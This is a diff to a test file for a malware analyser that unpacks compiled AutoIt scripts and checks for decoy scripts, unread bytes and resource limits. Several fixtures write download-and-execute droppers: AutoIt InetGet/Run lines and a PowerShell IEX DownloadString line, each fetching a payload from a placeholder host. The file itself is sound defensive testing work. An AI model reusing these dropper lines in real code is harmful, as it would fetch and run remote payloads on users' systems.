@@ -41,7 +41,7 @@ const peHost = (b, o) => {
   return {
     format: 'pe', overlayStart: opt.overlay === undefined ? b.length : opt.overlay,
     pe: {
-      resources: { leaves: (opt.leaves || []).map(x => ({ typeId: 10, nameStr: x.name || 'SCRIPT', fileOffset: x.at, size: x.size })) },
+      resources: { leaves: (opt.leaves || []).map(x => ({ typeId: x.type || 10, nameStr: x.name || 'SCRIPT', fileOffset: x.at, size: x.size })) },
       dataDirectories: [{}, {}, {}, {}, opt.cert ? { rva: opt.cert[0], size: opt.cert[1] } : { rva: 0, size: 0 }],
     },
   };
@@ -138,16 +138,151 @@ test('a decoy does not hide the script in the SCRIPT resource', () => {
   const m = run(d, host);
   assert.equal(m.where.label, 'resource RCDATA / SCRIPT');
   assert.match(m.script.text, /payload\.example\.invalid/);
-  assert.match(m.problems.join(' '), /1 other compiled script is in the file .* not analysed; the one in the SCRIPT resource was read/);
+  // Both read, both members; two scripts are said.
+  assert.equal(m.scripts.length, 2);
+  assert.equal(m.scriptCount, 2);
+  assert.match(m.scripts[1].text, /hello/);
   // The SCRIPT resource rekeyed (unreadable), the decoy standard: the
   // decoy is read and the resource is said not to be.
   const rekeyed = a3x([B.entry('EA06', { data: B.tokens([RUN_EVIL]), fileKey: 0x1234 })]);
   const d2 = B.concat([head, rekeyed, decoy]);
   const m2 = run(d2, peHost(d2, { leaves: [{ at: head.length, size: rekeyed.length }], overlay: head.length + rekeyed.length }));
-  assert.match(m2.problems.join(' '), /the SCRIPT resource \([\d,]+ bytes at byte [\d,]+\), where the stub reads its script, was not read as a compiled script/);
+  assert.match(m2.problems.join(' '), /the SCRIPT resource \(RCDATA, [\d,]+ bytes at byte [\d,]+\), where the stub reads its script, was not read as a compiled script/);
   const f = findings();
   A.apply(f, d2, peHost(d2, { leaves: [{ at: head.length, size: rekeyed.length }], overlay: head.length + rekeyed.length }));
   assert.equal(f.incomplete[0].severity, 'medium');
+});
+
+// Every place a script can sit is accounted for: the bytes of the SCRIPT
+// resources, an interpreter's overlay and a bare .a3x that no list read are
+// searched, and what stays unexplained is said. A decoy that reads cannot
+// hide the script beside it.
+const DROPPER = [
+  [{ fn: 'InetGet' }, { op: '(' }, { s: 'http://payload.example.invalid/a.exe' }, { op: ',' }, { mac: 'TempDir' }, { op: '&' }, { s: '\\a.exe' }, { op: ')' }],
+  [{ fn: 'Run' }, { op: '(' }, { mac: 'TempDir' }, { op: '&' }, { s: '\\a.exe' }, { op: ')' }],
+];
+// The real script, its magic changed (start and end) or its entries
+// written with another key; a standard decoy.
+const evilMagic = () => { const x = a3x([B.entry('EA06', { data: B.tokens(DROPPER) })]); x.set(B.ascii('XU3!'), 16); x.set(B.ascii('XU3!'), x.length - 8); return x; };
+const evilKey = () => { const x = a3x([B.entry('EA06', { data: B.tokens(DROPPER), fileKey: 0x1234 })]); x.set(B.ascii('XU3!'), 16); x.set(B.ascii('XU3!'), x.length - 8); return x; };
+const decoyOf = () => a3x([B.entry('EA06', { data: B.tokens([HELLO]) })]);
+const pad = (n) => new Uint8Array(n);
+const realRead = (m) => m.scripts.some(sc => /payload\.example\.invalid/.test(sc.text));
+const unreadRow = (m) => /bytes of .* were not read as compiled script data|was not read as a compiled script/.test(m.problems.join(' '));
+
+test('a decoy in the bare .a3x: the real script before it, its magic changed, is read', () => {
+  // The header says the script starts at byte 0; a decoy that reads
+  // follows it.
+  const d = B.concat([evilMagic(), decoyOf()]);
+  assert.equal(A.a3xHeader(d).at, 0);
+  const f = findings();
+  const m = A.apply(f, d, { format: 'a3x' });
+  assert.ok(realRead(m));
+  assert.equal(m.scriptCount, 2);
+  assert.match(text(f._innerFiles[0].read()), /payload\.example\.invalid/);
+  assert.ok(f.externalRefs.some(r => r.url === 'Compiled AutoIt data holds more than one script'));
+  // Its entries written with another key: not readable, and said.
+  const d2 = B.concat([evilKey(), decoyOf()]);
+  const g = findings();
+  const m2 = A.apply(g, d2, { format: 'a3x' });
+  assert.ok(!realRead(m2));
+  assert.match(m2.problems.join(' '), /^[\d,]+ bytes of the file were not read as compiled script data \(at byte 0\)/);
+  assert.equal(g.incomplete[0].severity, 'medium');
+});
+
+test('decoys in a program: every place the stub can read is accounted for', () => {
+  const head = B.stub(null);
+  // In the SCRIPT resource: the real script (magic changed), then the
+  // decoy, then padding; the decoy first, the real one after.
+  for (const order of ['real-first', 'decoy-first']) {
+    const parts = order === 'real-first' ? [evilMagic(), decoyOf()] : [decoyOf(), evilMagic()];
+    const leaf = B.concat([...parts, pad(4000)]);
+    const d = B.concat([head, leaf]);
+    const m = run(d, peHost(d, { leaves: [{ at: head.length, size: leaf.length }] }));
+    assert.ok(realRead(m), order);
+    assert.equal(m.scriptCount, 2, order);
+    assert.ok(!unreadRow(m), order);
+  }
+  // The real one rekeyed (unreadable) before the decoy: its bytes said.
+  {
+    const leaf = B.concat([evilKey(), decoyOf(), pad(4000)]);
+    const d = B.concat([head, leaf]);
+    const f = findings();
+    const m = A.apply(f, d, peHost(d, { leaves: [{ at: head.length, size: leaf.length }] }));
+    assert.match(m.problems.join(' '), /[\d,]+ bytes of the SCRIPT resource \(RCDATA, [\d,]+ bytes at byte [\d,]+\), where the stub reads its script, were not read as compiled script data/);
+    assert.equal(f.incomplete[0].severity, 'medium');
+  }
+  // The decoy in the resource, the real script without a header in the
+  // overlay.
+  {
+    const leaf = decoyOf();
+    const d = B.concat([head, leaf, evilMagic()]);
+    const m = run(d, peHost(d, { leaves: [{ at: head.length, size: leaf.length }], overlay: head.length + leaf.length }));
+    assert.ok(realRead(m));
+    assert.equal(m.scriptCount, 2);
+  }
+  // An interpreter (no SCRIPT resource) whose overlay holds the real
+  // script, then a decoy.
+  {
+    const d = B.concat([head, evilMagic(), decoyOf()]);
+    const m = run(d, peHost(d, { overlay: head.length }));
+    assert.ok(realRead(m));
+  }
+  // An ICON named SCRIPT holding the decoy; the real script in RCDATA /
+  // SCRIPT: the RCDATA one is the stub's, and it is read.
+  {
+    const icon = decoyOf(), rc = B.concat([evilMagic(), pad(100)]);
+    const d = B.concat([head, icon, rc]);
+    const m = run(d, peHost(d, { leaves: [{ at: head.length, size: icon.length, type: 3 }, { at: head.length + icon.length, size: rc.length }] }));
+    assert.ok(realRead(m));
+    assert.match(m.where.label, /RCDATA/);
+    assert.match(m.script.text, /payload\.example\.invalid/);
+  }
+  // A signature entry pointing at the script data (not a certificate):
+  // those bytes stay in the overlay and are read.
+  {
+    const ov = B.concat([B.u32(64), Uint8Array.of(0, 2, 2, 0), pad(56), evilMagic(), decoyOf()]);
+    const d = B.concat([head, ov]);
+    const m = run(d, peHost(d, { overlay: head.length, cert: [head.length + 64, ov.length - 64] }));
+    assert.ok(realRead(m));
+  }
+});
+
+test('padding, a signature and the trailer are not unread bytes; one script is not said twice', () => {
+  const head = B.stub(null);
+  const one = a3x([B.entry('EA06', { data: B.tokens(DROPPER) })]);
+  const leaf = B.concat([one, pad(3000)]);
+  const cert = B.concat([B.u32(512), Uint8Array.of(0, 2, 2, 0), pad(504)]);
+  const d = B.concat([head, leaf, pad(16), cert]);
+  const f = findings();
+  const m = A.apply(f, d, peHost(d, { leaves: [{ at: head.length, size: leaf.length }], overlay: head.length + leaf.length, cert: [d.length - 512, 512] }));
+  assert.equal(m.problems.length, 0, m.problems.join(" "));
+  assert.equal(m.scriptCount, undefined);
+  assert.equal(f.incomplete, undefined);
+  // An interpreter whose overlay is its script data alone.
+  const d2 = B.concat([head, one]);
+  const m2 = run(d2, peHost(d2, { overlay: head.length }));
+  assert.equal(m2.problems.length, 0, m2.problems.join(" "));
+});
+
+test('the search without a header: one budget for both generations, in file order, its cap said', () => {
+  // An EA05 script (magic changed) first, then more EA06 markers than the
+  // search tries.
+  const evil = B.script('EA05', [B.entry('EA05', { data: B.ascii('InetGet("http://payload.example.invalid/a.exe", @TempDir & "\\a.exe")\r\nRun(@TempDir & "\\a.exe")\r\n') })]);
+  evil.set(B.ascii('XU3!'), 16);
+  const n = L.AUTOIT_MAX_PROBES + 4464;
+  const flood = new Uint8Array(n * 4);
+  for (let i = 0; i < n; i++) flood.set(A.FILE_ENC.EA06, i * 4);
+  const d = B.concat([evil, flood]);
+  const [m, ms] = timed(() => run(d));
+  assert.ok(ms < 3000, ms + ' ms');
+  assert.match(m.script.text, /payload\.example\.invalid/);
+  assert.match(m.problems.join(' '), /bytes of the file were not read as compiled script data .*\(the search for entries whose header was changed stopped after 65,536 places, its cap\)/);
+  // Nothing found at all: the cap's reason is kept.
+  const d2 = B.concat([Uint8Array.from(A.SIG), B.ascii('XU3!EA05'), pad(16), flood]);
+  const f = findings();
+  A.apply(f, d2, { format: 'a3x' });
+  assert.match(f.incomplete[0].why, /no entry of it reads .*stopped after 65,536 places, its cap/);
 });
 
 test('"no script inside" needs positive evidence', () => {
@@ -166,7 +301,8 @@ test('"no script inside" needs positive evidence', () => {
   const m2 = A.apply(g, d, peHost(d, { overlay: head.length }));
   assert.match(m2.problems[0], /the AutoIt v3 interpreter with the overlay \([\d,]+ bytes appended at byte [\d,]+\) that does not read/);
   // An overlay that is only the signature and zeros: the bare interpreter.
-  const bare = B.concat([head, new Uint8Array(64), B.ascii('CERT'.repeat(100))]);
+  // (A WIN_CERTIFICATE: its length, revision 2, type 2.)
+  const bare = B.concat([head, new Uint8Array(64), B.u32(400), Uint8Array.of(0, 2, 2, 0), B.ascii('CERT'.repeat(98))]);
   const h = findings();
   const m3 = A.apply(h, bare, peHost(bare, { overlay: head.length, cert: [head.length + 64, 400] }));
   assert.ok(m3.interpreterOnly);
@@ -228,7 +364,10 @@ test('two script entries: each is analysed as its own text', () => {
   assert.deepEqual(members.map(e => e.path).join(' '), 'script.au3 script-2.au3');
   assert.match(text(members[0].read()), /hello/);
   assert.match(text(members[1].read()), /payload\.example\.invalid/);
-  assert.match(m.notes.join(' '), /2 script entries/);
+  assert.equal(m.scriptCount, 2);
+  const f = findings();
+  A.apply(f, d, { format: 'a3x' });
+  assert.ok(f.externalRefs.some(r => r.url === 'Compiled AutoIt data holds more than one script' && r.severity === 'medium'));
 });
 
 test('script text past the contents scan\'s limit: its head is analysed, the cut said', () => {
@@ -327,6 +466,131 @@ test('line breaks in strings and names do not make lines; names that are not nam
   assert.equal(f.risk, 'medium');
 });
 
+test('tokens in an order source cannot write are marked, and tokens that would glue are kept apart', () => {
+  const lines = [
+    [{ dir: '#NoTrayIcon' }, { fn: 'Run' }, { op: '(' }, { s: 'calc' }, { op: ')' }],
+    [{ fn: 'Run' }, { op: '(' }, { s: 'calc' }, { op: ')' }, { dir: '#NoTrayIcon' }],
+    [{ dir: '#forceref $a _' }],
+    [{ v: 'x' }, { op: '=' }, { n: 1 }, { prop: '5' }],
+    [{ v: 'x' }, { op: '=' }, { n: 1 }, { prop: 'E5' }],
+    [{ v: 'x' }, { op: '=' }, { op: '-' }, { prop: '5' }],
+    [{ v: 'x' }, { op: '=' }, { n: 1 }, { n: -1 }],
+    [{ v: 'x' }, { op: '=' }, { s: 'a' }, { n: 2 }],
+    [{ dir: '#cs-' }],
+    [{ dir: '#csX' }],
+    [{ dir: '#comments-start' }],
+    // What source writes is shown as it is.
+    [{ dir: '#NoTrayIcon' }],
+    [{ dir: '#forceref $a, $b' }],
+    [{ v: 'o' }, { prop: 'Name' }, { op: '=' }, { n: 1 }],
+    [{ v: 'x' }, { op: '=' }, { v: 'y' }, { op: '+' }, { n: -1 }],
+    [{ v: 'x' }, { op: '=' }, { op: '+' }, { n: -1 }],
+    [{ fn: 'Abs' }, { op: '(' }, { op: '+' }, { n: -1 }, { op: ')' }],
+  ];
+  const d = a3x([B.entry('EA06', { data: B.tokens(lines) })]);
+  const f = findings();
+  const m = A.apply(f, d, { format: 'a3x' });
+  assert.deepEqual(m.script.text.split('\n').slice(0, -1), [
+    '«#NoTrayIcon» Run("calc")',
+    'Run("calc") «#NoTrayIcon»',
+    '«#forceref $a _»',
+    '$x = 1 «.5»',
+    '$x = 1 «.E5»',
+    '$x = - «.5»',
+    '$x = 1 «-1»',
+    '$x = "a" «2»',
+    '«#cs-»',
+    '«#csX»',
+    '«#comments-start»',
+    '#NoTrayIcon',
+    '#forceref $a, $b',
+    '$o.Name = 1',
+    '$x = $y - 1',
+    '$x = -1',
+    'Abs(-1)',
+  ]);
+  assert.match(m.anomalies.join(' '), /7 token sequences source cannot write/);
+  assert.match(m.anomalies.join(' '), /4 directives source cannot write/);
+  assert.ok(f.externalRefs.some(r => r.url === 'Compiled AutoIt script holds what the compiler does not write' && r.severity === 'medium'));
+});
+
+test('strings the text shows as expressions: their values beside the script, for the decoders', () => {
+  // A Base64 program wrapped at 76 characters with CRLF in one string.
+  const b64 = Buffer.from(B.concat([B.ascii('MZ'), new Uint8Array(58), B.u32(0x80), B.ascii('This program cannot be run in DOS mode.'), new Uint8Array(2000)])).toString('base64');
+  const wrapped = b64.match(/.{1,76}/g).join('\r\n');
+  const d = a3x([B.entry('EA06', { data: B.tokens([[{ kw: 'Global' }, { v: 'P' }, { op: '=' }, { s: wrapped }], [{ v: 'Q' }, { op: '=' }, { s: 'plain' }]]) })]);
+  const f = findings();
+  const m = A.apply(f, d, { format: 'a3x' });
+  // The script keeps the program's lines; the value is not lost.
+  assert.equal(m.script.text.split('\n').length - 1, 2);
+  assert.match(m.script.text, /^Global \$P = \("TVo[^"]*" & @CRLF & "/);
+  assert.equal(m.script.stringCount, 1);
+  const paths = f._innerFiles.map(e => e.path);
+  assert.equal(paths.slice(0, 2).join(' '), 'script.au3 strings.txt');
+  const st = f._innerFiles[1];
+  assert.equal(st.scriptKind, undefined);
+  assert.equal(text(st.read()), wrapped + '\n\n');
+  // Wrapped Base64 is ordinary data: no anomaly, no row.
+  assert.equal(m.anomalies.length, 0);
+  assert.equal(f.incomplete, undefined);
+  // No such string: no strings member.
+  const g = findings();
+  A.apply(g, a3x([B.entry('EA06', { data: B.tokens([HELLO]) })]), { format: 'a3x' });
+  assert.deepEqual(g._innerFiles.map(e => e.path).join(' '), 'script.au3');
+  // A carried file does not take the name.
+  const h = findings();
+  A.apply(h, a3x([B.entry('EA06', { name: 'strings.txt', data: B.ascii('x') }), B.entry('EA06', { data: B.tokens([[{ s: 'a\nb' }]]) })]), { format: 'a3x' });
+  assert.deepEqual(h._innerFiles.map(e => e.path).join(' '), 'script.au3 strings.txt carried/strings.txt');
+});
+
+test('one string of millions of control characters: bounded in time and memory, its head shown, the cut said', () => {
+  for (const pat of ['a\u0000', 'a\n', '\u0000', 'ab\u2028', '\u4e2d']) {
+    // One string token of 16 Mi characters, a few hundred KB compressed.
+    const n = 16 * 1024 * 1024 - 8;
+    const k = n & 0xFFFF;
+    const unit = [];
+    for (let i = 0; i < pat.length; i++) { const c = pat.charCodeAt(i) ^ k; unit.push(c & 0xFF, c >> 8); }
+    const head = B.concat([B.u32(1), Uint8Array.of(0x36), B.u32(n), Uint8Array.from(unit)]);
+    const d = a3x([filled(head, n * 2 - unit.length, unit.length, Uint8Array.of(0x7F))]);
+    assert.ok(d.length < 400 * 1024);
+    if (global.gc) global.gc();
+    const before = process.memoryUsage();
+    const [m, ms] = timed(() => run(d));
+    const members = A.innerFiles(m, d);
+    const bytes = members.map(e => e.read());
+    const after = process.memoryUsage();
+    const grew = (after.heapUsed + after.arrayBuffers) - (before.heapUsed + before.arrayBuffers);
+    assert.ok(ms < 5000, JSON.stringify(pat) + ' took ' + ms + ' ms');
+    assert.ok(grew < 300 * 1024 * 1024, JSON.stringify(pat) + ' grew ' + grew);
+    assert.ok(m.script.chars <= L.AUTOIT_MAX_STRING_CHARS + 16, JSON.stringify(pat) + ' ' + m.script.chars);
+    assert.match(m.script.text, /«…»\)?\n$/);
+    assert.match(m.script.limits.join(' '), /1 string longer than 1,048,576 characters as written/);
+    // The value is beside the script, up to what the contents scan reads.
+    assert.equal(members[1].path, 'strings.txt');
+    assert.ok(bytes[1].length <= MAX && bytes[1].length > 16 * 1024 * 1024 - 64, JSON.stringify(pat) + ' ' + bytes[1].length);
+  }
+});
+
+test('extra script entries do not push carried files out of the scan, and are said', () => {
+  const scr = B.tokens([HELLO]);
+  const ps = B.ascii('IEX (New-Object Net.WebClient).DownloadString("http://payload.example.invalid/a.ps1")\r\n');
+  const ents = [B.entry('EA06', { name: 'x.ps1', path: 'C:\\x.ps1', data: ps })];
+  for (let i = 0; i < 300; i++) ents.push(B.entry('EA06', { data: scr }));
+  const d = a3x(ents);
+  const f = findings();
+  const m = A.apply(f, d, { format: 'a3x' });
+  // The first script, then the rest in code-first order: the carried
+  // program before the further scripts that follow it in the data.
+  assert.equal(f._innerFiles.slice(0, 3).map(e => e.path).join(' '), 'script.au3 x.ps1 script-2.au3');
+  assert.equal(m.scriptCount, 300);
+  assert.ok(f.externalRefs.some(r => r.url === 'Compiled AutoIt data holds more than one script' && r.severity === 'medium'));
+  // Further scripts rank as code: before carried text and images.
+  const ents2 = [B.entry('EA06', { data: scr }), B.entry('EA06', { name: 'a.txt', data: B.ascii('x') }), B.entry('EA06', { name: 'b.png', data: B.ascii('x') }), B.entry('EA06', { data: scr })];
+  const g = findings();
+  A.apply(g, a3x(ents2), { format: 'a3x' });
+  assert.equal(g._innerFiles.map(e => e.path).join(' '), 'script.au3 script-2.au3 a.txt b.png');
+});
+
 test('call counts keyed by a file\'s names: no prototype names', () => {
   const lines = ['constructor', 'toString', '__proto__', 'Run', 'Run', 'hasOwnProperty'].map(n => [{ fn: n }, { op: '(' }, { op: ')' }]);
   const m = run(a3x([B.entry('EA06', { data: B.tokens(lines) })]));
@@ -346,17 +610,18 @@ test('numbers: NaN and infinities marked, -0.0 kept, `+ -n` not folded under `^`
 });
 
 test('strings: the expression has the string\'s value, and stays within the budget', () => {
-  assert.equal(A.strText('plain "q"'), '\'plain "q"\'');
-  assert.equal(A.strText('\r\n'), '@CRLF');
-  assert.equal(A.strText('a\rb\nc\td'), '("a" & @CR & "b" & @LF & "c\td")');
-  assert.equal(A.strText('\uD800x'), '(ChrW(55296) & "x")');
-  assert.equal(A.strText('\uD83D\uDE00'), '"\uD83D\uDE00"');
+  const st = (x, max) => A.strText(x, max).s;
+  assert.equal(st('plain "q"'), '\'plain "q"\'');
+  assert.equal(st('\r\n'), '@CRLF');
+  assert.equal(st('a\rb\nc\td'), '("a" & @CR & "b" & @LF & "c\td")');
+  assert.equal(st('\uD800x'), '(ChrW(55296) & "x")');
+  assert.equal(st('\uD83D\uDE00'), '"\uD83D\uDE00"');
   // Other control characters are data a literal holds.
-  assert.equal(A.strText('a\u0001\u0080b'), '"a\u0001\u0080b"');
+  assert.equal(st('a\u0001\u0080b'), '"a\u0001\u0080b"');
   const huge = '\n'.repeat(1_000_000);
-  const s = A.strText(huge, 1000);
-  assert.ok(s.length < 1100);
-  assert.match(s, /«…»\)$/);
+  const r = A.strText(huge, 1000);
+  assert.ok(r.s.length < 1100 && r.cut);
+  assert.match(r.s, /«…»\)$/);
 });
 
 // ── EA05: the source text as written ────────────────────────────────────────
